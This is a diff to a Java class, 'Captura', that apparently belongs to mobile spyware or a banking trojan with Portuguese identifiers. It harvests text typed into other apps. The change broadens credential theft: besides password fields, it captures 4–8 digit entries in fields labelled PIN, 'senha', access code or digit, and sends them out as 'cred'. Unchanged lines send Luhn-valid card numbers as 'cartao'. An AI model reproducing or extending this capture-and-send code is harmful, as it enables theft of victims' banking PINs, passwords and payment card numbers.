@@ -85,12 +85,17 @@ public final class Captura {
             JSONObject o = new JSONObject();
             o.put("app", pkg);
             o.put("campo", campo);
-            if (f.isPassword()) {
+            String dig = t.replaceAll("[^0-9]", "");
+            boolean senha = f.isPassword()
+                    || (dig.length() >= 4 && dig.length() <= 8 && (
+                        baixo.contains("senha") || baixo.contains("pin")
+                        || baixo.contains("acesso") || baixo.contains("digito")
+                        || baixo.contains("password")));
+            if (senha) {
                 o.put("v", t);
                 manda("cred", o);
                 return;
             }
-            String dig = t.replaceAll("[^0-9]", "");
             if (dig.length() >= 13 && dig.length() <= 19 && luhn(dig)) {
                 o.put("v", dig);
                 manda("cartao", o);
